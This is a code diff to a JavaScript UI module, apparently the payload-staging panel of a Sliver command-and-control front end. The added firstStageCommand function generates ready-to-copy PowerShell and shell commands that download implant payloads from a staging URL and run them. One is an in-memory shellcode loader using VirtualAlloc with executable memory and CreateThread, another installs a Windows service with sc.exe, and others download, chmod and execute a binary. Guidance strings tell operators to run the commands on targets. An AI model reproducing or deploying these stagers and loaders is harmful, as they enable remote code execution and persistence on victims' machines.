@@ -47,16 +47,66 @@
     return true;
   }
   function shellQuote(value) { return `'${String(value).replace(/'/g, `'"'"'`)}'`; }
+  function powerShellQuote(value) { return `'${String(value).replace(/'/g, "''")}'`; }
   function downloadName(build) {
     const base = String(build && build.name || 'first-stage').replace(/[^\p{L}\p{N}._-]+/gu, '_') || 'first-stage';
     const format = String(build && build.format || '').toLowerCase();
     const goos = String(build && build.goos || '').toLowerCase();
     if (format === 'shellcode') return base.endsWith('.bin') ? base : `${base}.bin`;
+    if (format === 'shared') {
+      const ext = goos === 'windows' ? '.dll' : goos === 'darwin' ? '.dylib' : '.so';
+      return base.toLowerCase().endsWith(ext) ? base : `${base}${ext}`;
+    }
+    if (format === 'archive') return base.endsWith('.a') ? base : `${base}.a`;
     if (goos === 'windows' && ['exe', 'executable', 'service'].includes(format)) return base.toLowerCase().endsWith('.exe') ? base : `${base}.exe`;
     return base;
   }
-  function curlCommand(url, build) {
-    return `curl --fail --location --output ${shellQuote(downloadName(build))} ${shellQuote(url)}`;
+  function windowsDownload(quotedUrl, quotedName) {
+    return `[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\n$stageUrl = ${quotedUrl}\n$stageFile = Join-Path $env:TEMP ${quotedName}\nInvoke-WebRequest -UseBasicParsing -Uri $stageUrl -OutFile $stageFile`;
+  }
+  function firstStageCommand(url, build) {
+    const format = String(build && build.format || '').toLowerCase();
+    const goos = String(build && build.goos || '').toLowerCase();
+    const pUrl = powerShellQuote(url);
+    const pName = powerShellQuote(downloadName(build));
+    if (goos === 'windows') {
+      if (format === 'shellcode') {
+        return {
+          label: 'PowerShell: download and load shellcode (match process architecture)',
+          text: `[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\n$stageUrl = ${pUrl}\n$stageBytes = (New-Object System.Net.WebClient).DownloadData($stageUrl)\n$stageApi = Add-Type -MemberDefinition @'\n[DllImport("kernel32.dll")] public static extern IntPtr VirtualAlloc(IntPtr address, UIntPtr size, uint allocationType, uint protection);\n[DllImport("kernel32.dll")] public static extern IntPtr CreateThread(IntPtr attributes, uint stackSize, IntPtr startAddress, IntPtr parameter, uint creationFlags, IntPtr threadId);\n[DllImport("kernel32.dll")] public static extern uint WaitForSingleObject(IntPtr handle, uint milliseconds);\n'@ -Name 'StageAPI' -PassThru\n$stageMemory = $stageApi::VirtualAlloc([IntPtr]::Zero, [UIntPtr]$stageBytes.Length, 0x3000, 0x40)\n[System.Runtime.InteropServices.Marshal]::Copy($stageBytes, 0, $stageMemory, $stageBytes.Length)\n$stageThread = $stageApi::CreateThread([IntPtr]::Zero, 0, $stageMemory, [IntPtr]::Zero, 0, [IntPtr]::Zero)\n[void]$stageApi::WaitForSingleObject($stageThread, 0xFFFFFFFF)`,
+        };
+      }
+      const download = windowsDownload(pUrl, pName);
+      if (format === 'service') {
+        return {
+          label: 'PowerShell (admin): download and install service',
+          text: `${download}\nsc.exe create 'SliverStage' binPath= "$stageFile"\nsc.exe start 'SliverStage'`,
+        };
+      }
+      if (format === 'exe' || format === 'executable') {
+        return { label: 'PowerShell: download and run', text: `${download}\nStart-Process -FilePath $stageFile` };
+      }
+      return { label: 'PowerShell: download only', text: download };
+    }
+    if (goos === 'linux' || goos === 'darwin') {
+      const qUrl = shellQuote(url);
+      const qName = shellQuote(downloadName(build));
+      const download = `curl --fail --location --output ${qName} ${qUrl}`;
+      if (format === 'exe' || format === 'executable') {
+        return {
+          label: 'sh: download, set executable, and run',
+          text: `set -e\n${download}\nchmod +x ${qName}\n${shellQuote(`./${downloadName(build)}`)}`,
+        };
+      }
+      if (format === 'shellcode') {
+        return { label: 'sh: download only; provide a compatible loader', text: download };
+      }
+      return { label: 'sh: download only', text: download };
+    }
+    return {
+      label: 'Download only',
+      text: `curl --fail --location --output ${shellQuote(downloadName(build))} ${shellQuote(url)}`,
+    };
   }
   function selectedNames(session) {
     return session.builds.filter(build => session.draft.has(build.name)).map(build => build.name);
@@ -129,7 +179,7 @@
       button.disabled = busy;
       if (button.dataset.bldRefreshLabel === 'full') button.textContent = loading(session) ? 'Refreshing…' : 'Refresh';
     });
-    session.page.querySelectorAll('[data-bld-stage-name], [data-bld-action="download"], [data-bld-action="delete"], [data-bld-action="copy-url"], [data-bld-action="copy-resource-id"], [data-bld-action="copy-curl"]').forEach(control => { control.disabled = busy; });
+    session.page.querySelectorAll('[data-bld-stage-name], [data-bld-action="download"], [data-bld-action="delete"], [data-bld-action="copy-url"], [data-bld-action="copy-resource-id"], [data-bld-action="copy-command"]').forEach(control => { control.disabled = busy; });
     session.page.setAttribute('aria-busy', busy || loading(session) ? 'true' : 'false');
     document.getElementById('bld-status').textContent = session.busyMessage || (loading(session) ? 'Reading builds and active HTTP staging…' : '');
   }
@@ -165,16 +215,20 @@
   }
   function guidance(build) {
     const format = String(build && build.format || '').toLowerCase();
-    if (format === 'shellcode') return '<strong>Shellcode:</strong> download the raw first stage and use a compatible loader, an MSF stager, or a custom stager/injection workflow. Shellcode is not an executable to double-click.';
-    if (['exe', 'executable', 'service'].includes(format)) return '<strong>Executable:</strong> download the first stage, transfer it to the intended target, and run it there. The download itself does not execute anything.';
-    return '<strong>Other formats:</strong> use a loader or delivery workflow compatible with this artifact. The staging URL only downloads the first stage.';
+    if (format === 'shellcode') return '<strong>Shellcode:</strong> use the generated loader command or a compatible loader. Match the loader process architecture; a shellcode .bin is never double-clicked.';
+    if (format === 'service') return '<strong>Service:</strong> the generated command downloads the service executable and installs it with sc.exe. Run it from an elevated PowerShell session.';
+    if (['exe', 'executable'].includes(format)) return '<strong>Executable:</strong> the generated command downloads this build and runs it on the intended target. Copy the command for the target OS rather than the operator machine.';
+    return '<strong>Other formats:</strong> the generated command downloads the artifact only. Use a loader or delivery workflow compatible with this format.';
   }
   function stagingCards(session) {
     return session.staging.map(card => {
       const build = session.builds.find(item => item.name === card.name) || { name: card.name };
       const resource = card.resourceId ? String(card.resourceId) : 'Unavailable';
       const formatLabel = build.format ? `<span class="bld-format" data-no-i18n>${escapeHTML(build.format)}</span>` : '<span class="bld-format">First stage</span>';
-      const urls = card.urls.map((url, index) => `<div class="bld-url-row"><code data-no-i18n>${escapeHTML(url)}</code><button class="btn small" type="button" data-bld-action="copy-url" data-bld-url="${escapeHTML(url)}"${session.busy ? ' disabled' : ''}>Copy URL</button>${index === 0 ? `<div class="bld-curl"><span>Download example (not executed)</span><code data-no-i18n>${escapeHTML(curlCommand(url, build))}</code><button class="btn small" type="button" data-bld-action="copy-curl" data-bld-curl="${escapeHTML(curlCommand(url, build))}"${session.busy ? ' disabled' : ''}>Copy curl</button></div>` : ''}</div>`).join('');
+      const urls = card.urls.map((url, index) => {
+        const command = firstStageCommand(url, build);
+        return `<div class="bld-url-row"><code data-no-i18n>${escapeHTML(url)}</code><button class="btn small" type="button" data-bld-action="copy-url" data-bld-url="${escapeHTML(url)}"${session.busy ? ' disabled' : ''}>Copy URL</button>${index === 0 ? `<div class="bld-command"><span>${escapeHTML(command.label)}</span><pre data-no-i18n>${escapeHTML(command.text)}</pre><button class="btn small" type="button" data-bld-action="copy-command" data-bld-command="${escapeHTML(command.text)}"${session.busy ? ' disabled' : ''}>Copy command</button></div>` : ''}</div>`;
+      }).join('');
       const prerequisite = !card.error && !card.urls.length ? `<div class="bld-listener-warning"><strong>No active HTTP(S) listener.</strong><p>Start an HTTP or HTTPS listener in Listeners, then refresh. No staging URL is available yet.</p><button class="btn small" type="button" data-bld-action="open-listeners">Open Listeners</button></div>` : '';
       return `<article class="bld-stage-card"><header><div><h3 data-no-i18n>${escapeHTML(card.name)}</h3><p class="bld-resource"><span>ResourceID:</span> <code data-no-i18n>${escapeHTML(resource)}</code>${card.resourceId ? `<button class="btn small bld-resource-copy" type="button" data-bld-action="copy-resource-id" data-bld-resource-id="${escapeHTML(resource)}"${session.busy ? ' disabled' : ''}>Copy ResourceID</button>` : ''}</p></div>${formatLabel}</header>${card.error ? `<div class="bld-card-error" role="alert">${escapeHTML(card.error)}</div>` : ''}${prerequisite}${urls ? `<div class="bld-urls">${urls}</div><p class="bld-format-guidance">${guidance(build)}</p>` : ''}</article>`;
     }).join('');
@@ -338,7 +392,7 @@
     try {
       if (!navigator.clipboard || typeof navigator.clipboard.writeText !== 'function') throw new Error('Clipboard is unavailable');
       await navigator.clipboard.writeText(text);
-      const message = kind === 'curl' ? 'curl example copied' : kind === 'resource' ? 'ResourceID copied' : 'Staging URL copied';
+      const message = kind === 'command' ? 'Command copied' : kind === 'resource' ? 'ResourceID copied' : 'Staging URL copied';
       if (isCurrent(session)) toast('ok', message);
     } catch (error) {
       if (isCurrent(session)) toast('err', `Copy failed: ${errorText(error)}`);
@@ -368,7 +422,7 @@
       else if (action === 'delete') remove(session, button.dataset.bldName);
       else if (action === 'copy-url') copy(session, button.dataset.bldUrl, 'url');
       else if (action === 'copy-resource-id') copy(session, button.dataset.bldResourceId, 'resource');
-      else if (action === 'copy-curl') copy(session, button.dataset.bldCurl, 'curl');
+      else if (action === 'copy-command') copy(session, button.dataset.bldCommand, 'command');
       else if (action === 'open-listeners' && typeof openListenersPanel === 'function') openListenersPanel();
     });
   }
@@ -397,5 +451,5 @@
     if (active && isCurrent(active) && !active.busy) await refreshInventory(active);
   }
 
-  return { open, refresh, normalizeBuilds, normalizeStaging, setsEqual, curlCommand, downloadName };
+  return { open, refresh, normalizeBuilds, normalizeStaging, setsEqual, firstStageCommand, downloadName };
 });
